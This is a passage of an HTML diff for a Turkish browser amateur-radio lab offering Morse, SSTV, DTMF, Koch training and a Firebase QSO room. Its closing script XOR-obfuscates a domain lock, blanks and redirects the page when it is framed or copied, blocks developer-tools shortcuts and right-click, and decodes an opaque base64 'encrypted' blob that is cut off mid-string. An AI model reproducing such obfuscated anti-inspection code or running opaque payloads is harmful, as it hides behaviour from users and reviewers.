+          <option value="cyan">SİBER CYAN</option>
+        </select>
+
+        <label style="color:var(--muted);margin-left:3px;">AKIŞ:</label>
+        <select id="wfSpeedSel" class="sdr-select" onchange="setWaterfallSpeed(this.value)">
+          <option value="32">NORMAL</option>
+          <option value="18">HIZLI</option>
+          <option value="55">YAVAŞ</option>
+        </select>
+
+        <label style="color:var(--muted);margin-left:3px;">KONTRAST:</label>
+        <input id="wfGainSlider" type="range" min="0.6" max="2.2" step="0.05" value="1.05" style="width:68px;">
+
+        <button id="btnAutoTrack" class="source-btn active" onclick="toggleAutoTrack()" title="En güçlü CW taşıyıcı frekansını otomatik takip et">🎯 OTO-KİLİT</button>
+        <button id="btnToggleScope" class="source-btn active" onclick="toggleOscilloscope()" title="Canlı Osiloskop & Clipping göstergesini aç/kapat">〰️ SCOPE</button>
+        <button id="btnPauseWf" class="source-btn" onclick="toggleWaterfallPause()">⏸</button>
+        <button class="source-btn" onclick="clearWaterfall()" title="Şelaleyi temizle">🧹</button>
+      </div>
+    </div>
+
+    
+    <div id="micStatusBar" class="mic-status-bar hidden">
+      <div class="mic-left">
+        <span class="mic-live-dot"></span>
+        <span id="micDiagTxt" class="mic-diag-txt">MİKROFON HAZIRLANIYOR...</span>
+        <select id="micDeviceSel" class="sdr-select" onchange="onMicDeviceChange(this.value)" style="max-width:250px;" title="Bilgisayardaki mikrofon cihazını seç (ör. Type-C Kulaklık)">
+          <option value="">Varsayılan Mikrofon</option>
+        </select>
+        <button class="source-btn" style="padding:4px 7px;font-size:10px;" onclick="refreshMicDevices(true)" title="Takılı ses cihazlarını yeniden tara">🔄</button>
+      </div>
+      <div class="mic-vu-wrap" title="Mikrofondan gelen canlı ses seviyesi (konuştuğunda veya ses geldiğinde yeşil bar hareket etmeli)">
+        <span style="color:var(--muted);font-size:9.5px;font-weight:800;">VU:</span>
+        <div class="mic-vu-track"><div id="micVuFill" class="mic-vu-fill"></div></div>
+        <span id="micDbVal" class="mic-db-val">-∞ dB</span>
+      </div>
+      <div class="sdr-group">
+        <button id="btnMicMonitor" class="source-btn" style="padding:5px 9px;font-size:10px;" onclick="toggleMicMonitor()" title="Kulaklık takılıysa kendi mikrofon sesini anlık duyarak test et (Hoparlörde açma, yankı yapar)">🎧 MONİTÖR: KAPALI</button>
+      </div>
+    </div>
+
+    <div id="sdrStage" class="sdr-stage" title="Şelale veya spektrumda herhangi bir sinyalin üzerine tıklayarak RX filtresini o frekansa kilitle">
+      <canvas id="spectrumCanvas"></canvas>
+      <canvas id="waterfallCanvas"></canvas>
+      <canvas id="scopeCanvas"></canvas>
+      <div class="sdr-hud-overlay">
+        <span id="hudSourceTag" class="hud-tag ok">KAYNAK: DÂHİLİ STÜDYO</span>
+        <span id="hudTuneTag" class="hud-tag">RX KİLİT: 700 Hz • ÇÖZÜNÜRLÜK: 5.9 Hz/bin (8192-FFT)</span>
+      </div>
+      <div id="hoverTip" class="hover-tip">700 Hz</div>
+    </div>
+  </section>
+
+  
+  <main class="lab-grid">
+
+    
+    <section class="card">
+      <div class="card-head">
+        <span class="card-title">⚡ 1. MORS VERİCİ (CW TX) &amp; MANİPLE</span>
+        <span id="txStateBadge" class="card-sub-badge">HAZIR</span>
+      </div>
+
+      <textarea id="txInput" class="hud-textarea" maxlength="600" placeholder="Mors koduna çevrilecek mesajı yaz... (Türkçe karakterler otomatik uyarlanır)">CQ CQ DE SECOVVV K</textarea>
+
+      <div class="preset-row">
+        <button class="chip" onclick="loadTxPreset('SOS SOS SOS')">SOS</button>
+        <button class="chip" onclick="loadTxPreset('CQ CQ DE SECOVVV PSE K')">CQ DE SECOVVV</button>
+        <button class="chip" onclick="loadTxPreset('MAYDAY MAYDAY TC-SEC')">MAYDAY</button>
+        <button class="chip" onclick="loadTxPreset('QTH ISTANBUL 73')">QTH 73</button>
+        <button class="chip" onclick="loadTxPreset('TEST 12345')">TEST 12345</button>
+      </div>
+
+      <div id="morsePreview" class="morse-preview selectable"></div>
+
+      <div class="slider-grid">
+        <div class="slider-box">
+          <div class="slider-top"><span>HIZ (WPM)</span><span id="wpmVal" class="slider-val">18 WPM</span></div>
+          <input id="wpmSlider" type="range" min="5" max="40" step="1" value="18">
+        </div>
+        <div class="slider-box">
+          <div class="slider-top"><span>TON (Hz)</span><span id="txFreqVal" class="slider-val">700 Hz</span></div>
+          <input id="txFreqSlider" type="range" min="350" max="1200" step="10" value="700">
+        </div>
+      </div>
+
+      <div class="btn-row">
+        <button id="btnTxPlay" class="btn btn-tx" onclick="toggleMorseTx()">▶ MORS YAYINLA (TX)</button>
+        <button class="btn btn-cyan" onclick="exportMorseWav()" title="Mors sinyalini WAV olarak indir">💾 WAV İNDİR</button>
+        <label class="toggle-row" style="padding:5px 8px;gap:6px;flex:0 0 auto;">
+          <input id="farnsworthChk" type="checkbox">
+          <span>Farnsworth</span>
+        </label>
+      </div>
+
+      
+      <div id="keyerPad" class="keyer-pad">
+        <div class="keyer-title">🔘 DÜZ TELGRAF MANİPLESİ (BASILI TUT / SPACE)</div>
+        <div class="keyer-sub">Kısa bas = Nokta (·) • Uzun bas = Çizgi (−) • Yumuşak zarf (sıfır çapak)</div>
+      </div>
+      <div class="iambic-row" title="Elektronik Iambic Mode-B Keyer: Z=Otomatik Nokta, X=Otomatik Çizgi, İkisine birden bas=Alternatif · − · −">
+        <div id="paddleDit" class="iambic-paddle">⚡ IAMBIC · DİT (Z)</div>
+        <div id="paddleDah" class="iambic-paddle">⚡ IAMBIC − DAH (X)</div>
+      </div>
+    </section>
+
+    
+    <section class="card">
+      <div class="card-head">
+        <span class="card-title">📡 2. CANLI MORS ÇÖZÜCÜ (GOERTZEL RX)</span>
+        <div class="btn-row" style="gap:4px;">
+          <button class="btn btn-ghost" onclick="copyDecodedText()">📋 KOPYALA</button>
+          <button class="btn btn-ghost" onclick="clearDecodedText()">🗑 TEMİZLE</button>
+        </div>
+      </div>
+
+      <div class="rx-telemetry">
+        <div class="rx-stat">
+          <div id="rxFreqStat" class="rx-stat-val" style="color:var(--cyan);">700 Hz</div>
+          <div class="rx-stat-lbl">KİLİT FREKANS</div>
+        </div>
+        <div class="rx-stat">
+          <div id="rxWpmStat" class="rx-stat-val">18 WPM</div>
+          <div class="rx-stat-lbl">TAHMİNİ HIZ</div>
+        </div>
+        <div class="rx-stat">
+          <div id="rxSnrStat" class="rx-stat-val" style="color:var(--amber);">0.0 dB</div>
+          <div class="rx-stat-lbl">SİNYAL / SNR</div>
+        </div>
+        <div class="rx-stat">
+          <div id="rxCharCount" class="rx-stat-val" style="color:var(--purple);">0</div>
+          <div class="rx-stat-lbl">ÇÖZÜLEN</div>
+        </div>
+      </div>
+
+      <div id="rxTerminal" class="rx-terminal selectable"></div>
+
+      <div class="rx-live-buf">
+        <div>
+          <span id="rxToneLed" class="rx-tone-led"></span>
+          <span style="color:var(--muted);">ANLIK SEMBOL:</span>
+          <span id="rxSymBuf" style="color:var(--amber);font-weight:900;letter-spacing:2px;margin-left:4px;">—</span>
+        </div>
+        <span id="rxThreshLabel" style="color:var(--cyan);font-size:10px;">OTO-EŞİK</span>
+      </div>
+
+      <div class="slider-grid">
+        <div class="slider-box">
+          <div class="slider-top"><span>HARİCİ GİRİŞ PREAMP</span><span id="extGainVal" class="slider-val">100%</span></div>
+          <input id="extGainSlider" type="range" min="0.5" max="4.0" step="0.1" value="1.0" title="Mikrofon veya Sekme sesi kısık geliyorsa yükselt">
+        </div>
+        <div class="slider-box">
+          <div class="slider-top"><span>ÇÖZÜCÜ EŞİK</span><span id="rxThreshVal" class="slider-val">OTOMATİK</span></div>
+          <input id="rxThreshSlider" type="range" min="0" max="100" step="1" value="0" title="0 = Otomatik Adaptif Eşik, 1–100 = Manuel Hassasiyet">
+        </div>
+      </div>
+
+      <div id="fileDropZone" class="dropzone" onclick="document.getElementById('audioFileInput').click()">
+        📁 <b>Mors veya SSTV Ses Dosyası Bırak / Seç (.WAV, .MP3, .OGG)</b><br>
+        <span id="loadedFileInfo" style="color:var(--cyan);font-size:9.5px;">Yüklenen dosya anında çevrimdışı çözülür veya şelalede canlı oynatılır</span>
+      </div>
+
+      <div id="fileActionsRow" class="btn-row hidden">
+        <button class="btn btn-tx" style="padding:6px 10px;font-size:10px;" onclick="decodeLoadedAudioOffline()">⚡ ANINDA MORS ÇÖZ</button>
+        <button class="btn btn-cyan" style="padding:6px 10px;font-size:10px;" onclick="playLoadedAudioLive()">▶ ŞELALEDE OYNAT</button>
+        <button class="btn btn-amber" style="padding:6px 10px;font-size:10px;" onclick="decodeLoadedSstvOffline()">🖼️ SSTV ÇÖZ</button>
+      </div>
+    </section>
+
+    
+    <section class="card">
+      <div class="sub-tabs">
+        <button id="subTabSstv" class="sub-tab active" onclick="switchSubTab('sstv')">📺 SSTV</button>
+        <button id="subTabDtmf" class="sub-tab" onclick="switchSubTab('dtmf')">☎️ DTMF</button>
+        <button id="subTabKoch" class="sub-tab" onclick="switchSubTab('koch')">🎓 KOCH</button>
+        <button id="subTabRoom" class="sub-tab" onclick="switchSubTab('room')">📡 2P ODA</button>
+        <button id="subTabAero" class="sub-tab" onclick="switchSubTab('aero')">✈️ HAVACILIK</button>
+        <button id="subTabDsp" class="sub-tab" onclick="switchSubTab('dsp')">🎛️ DSP</button>
+      </div>
+
+      
+      <div id="paneSstv" class="sub-pane">
+        <div class="sstv-mode-bar">
+          <div style="display:flex;align-items:center;gap:6px;">
+            <span style="color:var(--muted);font-weight:800;">MOD:</span>
+            <select id="sstvModeSel" class="sdr-select" onchange="setSstvMode(this.value)" style="padding:3px 6px;font-size:10px;">
+              <option value="robot36">Robot 36 Color (320×240 • 36sn • VIS 8)</option>
+              <option value="pd120">ISS PD120 HD (640×496 • 126sn • VIS 95)</option>
+              <option value="martin1">Martin M1 (320×256 • 114sn • VIS 44)</option>
+              <option value="scottie1">Scottie 1 (320×256 • 110sn • VIS 60)</option>
+              <option value="fast">SECOVVV Hızlı (160×120 • 9.4sn • VIS 111)</option>
+            </select>
+          </div>
+          <span id="sstvVisBadge" class="vis-badge">VIS: OTO</span>
+        </div>
+
+        <div class="sstv-pair">
+          <div class="sstv-screen-box">
+            <div class="sstv-label"><span id="sstvTxResLbl">TX (320×240)</span><span style="color:var(--amber);">FM 1.5–2.3k</span></div>
+            <canvas id="sstvTxCanvas" class="sstv-canvas" width="320" height="240"></canvas>
+          </div>
+          <div class="sstv-screen-box">
+            <div class="sstv-label"><span>RX TARAMA</span><span id="sstvRxLineLbl" style="color:var(--green);">0/240</span></div>
+            <canvas id="sstvRxCanvas" class="sstv-canvas" width="320" height="240"></canvas>
+          </div>
+        </div>
+
+        <div class="sstv-progress"><div id="sstvProgressBar" class="sstv-progress-bar"></div></div>
+
+        <div class="rx-live-buf" style="padding:4px 8px;font-size:10px;">
+          <div style="display:flex;align-items:center;gap:5px;">
+            <span id="sstvSyncLed" class="rx-tone-led"></span>
+            <span id="sstvLiveHzLbl" style="color:var(--cyan);font-weight:900;">1900 Hz</span>
+            <span id="sstvEngineLbl" style="color:var(--muted);">• BEKLEMEDE</span>
+          </div>
+          <div style="display:flex;align-items:center;gap:5px;">
+            <span style="color:var(--muted);cursor:pointer;" onclick="resetSstvSlant()" title="0.0%'a sıfırlamak için tıkla">EĞİM:</span>
+            <input id="sstvSlantSlider" type="range" min="-2.5" max="2.5" step="0.05" value="0" style="width:62px;" title="Harici mikrofon/telsiz saat kayması varsa görüntüyü düzeltir">
+            <span id="sstvSlantVal" style="color:var(--amber);min-width:34px;text-align:right;cursor:pointer;" onclick="resetSstvSlant()" title="0.0%'a sıfırlamak için tıkla">0.0%</span>
+          </div>
+        </div>
+
+        <div class="preset-row">
+          <button class="chip" onclick="drawSstvTestCard('flag')">🇹🇷 TÜRK BAYRAĞI</button>
+          <button class="chip" onclick="drawSstvTestCard('bursaspor')">🐊 BURSASPOR</button>
+          <button class="chip" onclick="drawSstvTestCard('ataturk')">✍️ ATATÜRK İMZASI</button>
+          <button class="chip" style="color:var(--cyan);border-color:rgba(0,229,255,0.45);" onclick="document.getElementById('sstvImgInput').click()">📷 RESİM YÜKLE</button>
+          <input id="sstvImgInput" type="file" accept="image/*" class="hidden" onchange="handleSstvImageUpload(event)">
+        </div>
+
+        <div class="btn-row">
+          <button id="btnSstvTx" class="btn btn-tx" onclick="toggleSstvTx()">▶ SSTV YAYINLA</button>
+          <button id="btnSstvRxListen" class="btn btn-amber" onclick="toggleSstvExternalRx()" title="Seçili kaynaktan (Sekme Sesi veya Mikrofon) gelen Robot 36 / Martin M1 / Scottie 1 yayınını canlı çözer. Dâhili moddaysan otomatik Mikrofonu açar.">📡 SSTV RX</button>
+          <button class="btn btn-cyan" onclick="resyncSstvRx()" title="Mikrofon iznini bozmadan taramayı sıfırla ve bir sonraki 1200 Hz satır başından yeniden kilitle">🔄 RESYNC</button>
+          <button class="btn btn-ghost" onclick="exportSstvWav()" title="Seçili uluslararası modda SSTV WAV indir">💾 WAV</button>
+          <button class="btn btn-ghost" onclick="saveSstvRxPng()" title="Çözülen RX görüntüsünü PNG olarak kaydet">🖼️ PNG</button>
+        </div>
+        <div class="sstv-overlay-bar">
+          <label style="display:flex;align-items:center;gap:4px;cursor:pointer;color:var(--cyan);font-weight:800;">
+            <input id="sstvOverlayChk" type="checkbox">
+            <span>BANT:</span>
+          </label>
+          <input id="sstvOverlayInput" class="hud-input" type="text" maxlength="38" value="DE SECOVVV • ISTANBUL • SSTV" style="padding:3px 7px;font-size:9.5px;" placeholder="Çağrı İşareti & Bilgi Bandı">
+        </div>
+
+        <div id="sstvGalleryWrap" class="sstv-gallery-wrap hidden">
+          <div style="display:flex;justify-content:space-between;align-items:center;font-family:var(--mono);font-size:9px;color:var(--green);font-weight:800;">
+            <span id="sstvGalleryCount">🖼️ RX GALERİSİ (0)</span>
+            <button class="btn btn-ghost" style="padding:2px 6px;font-size:8.5px;" onclick="clearSstvGallery()">TEMİZLE</button>
+          </div>
+          <div id="sstvGallery" class="sstv-gallery"></div>
+        </div>
+      </div>
+
+      
+      <div id="paneDtmf" class="sub-pane hidden">
+        <div id="dtmfPad" class="dtmf-grid"></div>
+
+        <div class="rx-live-buf" style="padding:5px 8px;font-size:11px;">
+          <div style="display:flex;align-items:center;gap:5px;min-width:0;overflow:hidden;">
+            <span id="dtmfRxLed" class="rx-tone-led"></span>
+            <span style="color:var(--muted);font-size:9.5px;">RX:</span>
+            <span id="dtmfRxDisplay" class="selectable" style="color:var(--green);font-weight:900;letter-spacing:2px;overflow:hidden;text-overflow:ellipsis;">—</span>
+          </div>
+          <div style="display:flex;gap:4px;">
+            <button id="btnDtmfRx" class="btn btn-amber" style="padding:4px 8px;font-size:9.5px;" onclick="toggleDtmfRx()">📡 DTMF RX</button>
+            <button class="btn btn-ghost" style="padding:4px 6px;font-size:9.5px;" onclick="copyDtmfRx()" title="Kopyala">📋</button>
+            <button class="btn btn-ghost" style="padding:4px 6px;font-size:9.5px;" onclick="clearDtmfRx()" title="Temizle">🗑</button>
+          </div>
+        </div>
+
+        <div class="sstv-mode-bar" style="flex-direction:column;align-items:stretch;gap:6px;padding:7px 8px;">
+          <div style="font-size:9.5px;color:var(--cyan);font-weight:900;">📡 RÖLE TETİKLEME (1750 Hz) &amp; CTCSS ALT TON</div>
+          <div class="btn-row">
+            <button id="btnBurst1750" class="btn btn-amber" style="flex:1;padding:6px 8px;font-size:10px;" onpointerdown="start1750Burst()" onpointerup="stop1750Burst()" onpointerleave="stop1750Burst()">🔔 1750 Hz RÖLE TONU (BASILI TUT)</button>
+          </div>
+          <div class="btn-row">
+            <select id="ctcssSel" class="sdr-select" style="flex:1;font-size:10px;" onchange="onCtcssChange()"></select>
+            <button id="btnCtcssToggle" class="btn btn-cyan" style="padding:6px 9px;font-size:10px;" onclick="toggleCtcssTone()">CTCSS: KAPALI</button>
+          </div>
+        </div>
+      </div>
+
+      
+      <div id="paneKoch" class="sub-pane hidden">
+        <div class="sstv-mode-bar">
+          <div style="display:flex;align-items:center;gap:5px;flex:1;">
+            <span style="color:var(--muted);font-weight:800;">MOD:</span>
+            <select id="kochLevelSel" class="sdr-select" style="flex:1;padding:3px 6px;font-size:10px;"></select>
+          </div>
+          <span id="kochScoreBadge" class="vis-badge" style="color:var(--green);border-color:rgba(0,255,136,0.45);">%0 • SERİ: 0</span>
+        </div>
+
+        <div class="btn-row">
+          <button id="btnKochPlay" class="btn btn-tx" style="padding:7px 10px;font-size:10.5px;" onclick="startKochTest()">▶ GİZLİ MORS ÇAL</button>
+          <button class="btn btn-cyan" style="padding:7px 9px;font-size:10.5px;" onclick="replayKochTest()" title="Aynı diziyi tekrar dinle">🔁 TEKRAR</button>
+          <button class="btn btn-amber" style="padding:7px 9px;font-size:10.5px;" onclick="gradeKochAnswer()">✓ KONTROL</button>
+        </div>
+
+        <input id="kochAnswerInput" class="hud-input" type="text" maxlength="64" placeholder="Duyduğun Mors kodunu buraya yaz ve Enter'a bas..." style="text-transform:uppercase;letter-spacing:1.5px;">
+
+        <div id="kochResultBox" class="koch-diff selectable">
+          <span style="color:var(--muted);font-size:10px;">🎓 <b>Koch Metodu:</b> Gerçek hızda (sol paneldeki WPM) gizli Mors çalar. Sınav sırasında otomatik RX çözücü gizlenir; kulağınla duyup yaz, anında harf bazlı notunu gör.</span>
+        </div>
+      </div>
+
+      
+      <div id="paneRoom" class="sub-pane hidden">
+        <div class="room-bar">
+          <input id="roomCallInput" class="hud-input" type="text" maxlength="12" placeholder="Çağrı İşareti (SECOVVV)" value="SECOVVV" style="max-width:128px;">
+          <input id="roomCodeInput" class="hud-input" type="text" inputmode="numeric" maxlength="4" placeholder="4 Hane Oda" style="max-width:96px;text-align:center;letter-spacing:2px;">
+          <button id="btnRoomCreate" class="btn btn-tx" style="padding:7px 9px;font-size:10px;flex:0 0 auto;" onclick="createMorseRoom()">➕ ODA KUR</button>
+          <button id="btnRoomJoin" class="btn btn-cyan" style="padding:7px 9px;font-size:10px;" onclick="joinMorseRoom()">🔗 KATIL</button>
+          <button id="btnRoomLeave" class="btn btn-ghost hidden" style="color:var(--red);border-color:rgba(255,46,76,0.5);" onclick="leaveMorseRoom()">🚪 AYRIL</button>
+        </div>
+
+        <div class="room-status-grid">
+          <div id="roomMeBox" class="station-box">
+            <div style="display:flex;align-items:center;gap:6px;min-width:0;">
+              <span id="roomMeDot" class="st-dot"></span>
+              <span id="roomMeLbl" style="color:var(--cyan);font-weight:800;overflow:hidden;text-overflow:ellipsis;">BAĞLI DEĞİL</span>
+            </div>
+            <span id="roomCodeBadge" style="color:var(--green);font-weight:900;cursor:pointer;" onclick="copyRoomCode()" title="Oda kodunu kopyala">—</span>
+          </div>
+          <div id="roomPeerBox" class="station-box">
+            <div style="display:flex;align-items:center;gap:6px;min-width:0;">
+              <span id="roomPeerDot" class="st-dot"></span>
+              <span id="roomPeerLbl" style="color:var(--muted);font-weight:800;overflow:hidden;text-overflow:ellipsis;">KARŞI İSTASYON YOK</span>
+            </div>
+            <span id="roomPeerState" style="color:var(--amber);font-size:9px;">BEKLENİYOR</span>
+          </div>
+        </div>
+
+        <div id="qsoLog" class="qso-log">
+          <div class="qso-sys">📡 2 Kişilik Online Mors (CW) QSO Odası hazır. <b>ODA KUR</b> ile 4 haneli kod üretip arkadaşına ver. Odadayken <b>Maniple (SPACE)</b> canlı olarak karşı istasyonun şelalesinde ve hoparlöründe çalar!</div>
+        </div>
+
+        <div class="preset-row">
+          <button class="chip" onclick="sendRoomQsoText('CQ CQ DE ' + getRoomCallsign() + ' K')">CQ</button>
+          <button class="chip" onclick="sendRoomQsoText('UR RST 599 599 K')">RST 599</button>
+          <button class="chip" onclick="sendRoomQsoText('QSL ROGER FB K')">QSL FB</button>
+          <button class="chip" onclick="sendRoomQsoText('TNX QSO 73 SK')">73 SK</button>
+        </div>
+
+        <div class="btn-row">
+          <button id="btnRoomSendTx" class="btn btn-amber" style="flex:1;font-size:10px;padding:7px 8px;" onclick="sendRoomTxBox()" disabled>📤 MORS GÖNDER</button>
+          <button id="btnRoomSendSstv" class="btn btn-cyan" style="font-size:10px;padding:7px 8px;" onclick="sendRoomSstvImage()" disabled title="SSTV TX tuvalindeki görüntüyü odadaki karşı istasyona gönder">📺 SSTV GÖNDER</button>
+          <label class="toggle-row" style="padding:5px 8px;gap:5px;flex:0 0 auto;">
+            <input id="roomAutoPlayChk" type="checkbox" checked>
+            <span style="font-size:9.5px;">Oto-Çal</span>
+          </label>
+          <button class="btn btn-ghost" style="padding:6px 8px;" onclick="clearQsoLog()" title="QSO sohbet günlüğünü temizle">🗑</button>
+        </div>
+      </div>
+
+      
+      <div id="paneAero" class="sub-pane hidden">
+        <div class="btn-row">
+          <button id="btnAeroSpeak" class="btn btn-amber" style="flex:1;" onclick="speakAviationRadio()">🎙️ VHF TELSİZDEN OKU</button>
+          <button class="btn btn-cyan" onclick="playRogerBeep()" title="Çift tonlu Roger Beep çal">🔔 ROGER</button>
+          <button class="btn btn-ghost" onclick="copyPhoneticText()" title="Fonetik okunuşu panoya kopyala">📋 KOPYALA</button>
+        </div>
+
+        <div id="phoneticGrid" class="phonetic-grid"></div>
+
+        <div style="font-family:var(--mono);font-size:9.5px;color:var(--cyan);font-weight:900;">HIZLI Q-KODLARI &amp; HAVACILIK ÇAĞRILARI (TIKLA → TX)</div>
+        <div id="qCodeList" class="qcode-list"></div>
+      </div>
+
+      
+      <div id="paneDsp" class="sub-pane hidden">
+        <div class="slider-grid">
+          <div class="slider-box">
+            <div class="slider-top"><span>ANA SES (MONİTÖR)</span><span id="masterVolVal" class="slider-val">75%</span></div>
+            <input id="masterVolSlider" type="range" min="0" max="1" step="0.01" value="0.75">
+          </div>
+          <div class="slider-box">
+            <div class="slider-top"><span>QRN (STATİK PARAZİT)</span><span id="qrnVal" class="slider-val">0%</span></div>
+            <input id="qrnSlider" type="range" min="0" max="100" step="1" value="0">
+          </div>
+        </div>
+
+        <div class="slider-box">
+          <div class="slider-top"><span>QSB (İYONOSFERİK DALGALANMA / FADING)</span><span id="qsbVal" class="slider-val">0%</span></div>
+          <input id="qsbSlider" type="range" min="0" max="100" step="1" value="0">
+        </div>
+
+        <label class="toggle-row">
+          <span>📻 VHF Havacılık Bandpass Filtresi (300–2800 Hz)</span>
+          <input id="vhfFilterChk" type="checkbox" checked>
+        </label>
+        <label class="toggle-row">
+          <span>🔔 PTT Squelch &amp; Roger Beep (Yayın Başında/Sonunda)</span>
+          <input id="rogerBeepChk" type="checkbox" checked>
+        </label>
+        <label class="toggle-row">
+          <span>⚡ 50 Hz Şebeke / Lamba Vızıltısı (Retro Telsiz)</span>
+          <input id="humChk" type="checkbox">
+        </label>
+
+        <div class="btn-row">
+          <button class="btn btn-amber" style="flex:1;" onclick="runBrowserDiagnostics()">🧪 PERFORMANS &amp; STRES TESTİ</button>
+          <button class="btn btn-cyan" onclick="resetDspSettings()" title="QRN, QSB ve 50 Hz vızıltıyı kapatıp temiz stüdyo hattına dön">↺ TEMİZ HAT</button>
+        </div>
+        <div id="diagBox" class="diag-box selectable">Sistem hazır. Stres testini çalıştırarak Mors, Goertzel, SSTV FM ve 8192-FFT Şelale hızını tarayıcında ölçebilirsin.</div>
+      </div>
+    </section>
+
+  </main>
+
+  <div id="toast" class="toast">Bilgi</div>
+
+  
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
+
+
+<script>
+(function(){
+  var _d=function(a){return String.fromCharCode.apply(null,a.map(function(c){return c^73}))};
+  var _h=_d([58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38]);
+  var _r=_d([33, 61, 61, 57, 58, 115, 102, 102, 58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38, 102, 58, 44, 42, 38, 63, 63, 63, 100, 58, 32, 39, 48, 40, 37, 100, 37, 40, 43, 103, 33, 61, 36, 37]);
+  var _kill=function(){
+    try{document.documentElement.innerHTML="";}catch(_e){}
+    try{if(window.top!==window.self)window.top.location.replace(_r);}catch(_e){}
+    try{window.location.replace(_r);}catch(_e){window.location.href=_r;}
+  };
+  var _inFrame=false;
+  try{_inFrame=(window.top!==window.self);}catch(_e){_inFrame=true;}
+  if(_inFrame){_kill();return;}
+  var _c=(window.location&&window.location.hostname?window.location.hostname:"").toLowerCase();
+  var _pr=(window.location&&window.location.protocol?window.location.protocol:"").toLowerCase();
+  if(_c!==_h||(_pr!=="https:"&&_pr!=="http:")){_kill();return;}
+  document.addEventListener("contextmenu",function(e){
+    if(e.target&&/^(INPUT|TEXTAREA)$/.test(e.target.tagName))return;
+    e.preventDefault();
+  },true);
+  document.addEventListener("keydown",function(e){
+    var k=(e.key||"").toUpperCase();
+    var cs=e.ctrlKey&&e.shiftKey;
+    if(k==="F12"||(cs&&(k==="I"||k==="J"||k==="C"||k==="K"))||(e.ctrlKey&&!e.altKey&&(k==="U"||k==="S"))){
+      e.preventDefault();e.stopPropagation();return false;
+    }
+  },true);
+  try{
+    console.clear();
+    console.log("%cDUR! %cSECOVVV TELIF HAKKI KORUMASI","color:#ff2a4b;font-size:28px;font-weight:900;","color:#00f0ff;font-size:18px;font-weight:800;");
+    console.log("%cBu sayfanin kaynak kodlari sifrelenmis ve "+_h+" alan adina kilitlenmistir. Izinsiz kopyalanmasi yasaktir.","color:#cbd5e1;font-size:13px;");
+  }catch(_e){}
+  if(false){
+    setInterval(function(){
+      var _t0=performance.now();
+      (function(){return false;}["constructor"]("debugger")());
+      if(performance.now()-_t0>120){_kill();}
+    },2500);
+  }
+  var _p=atob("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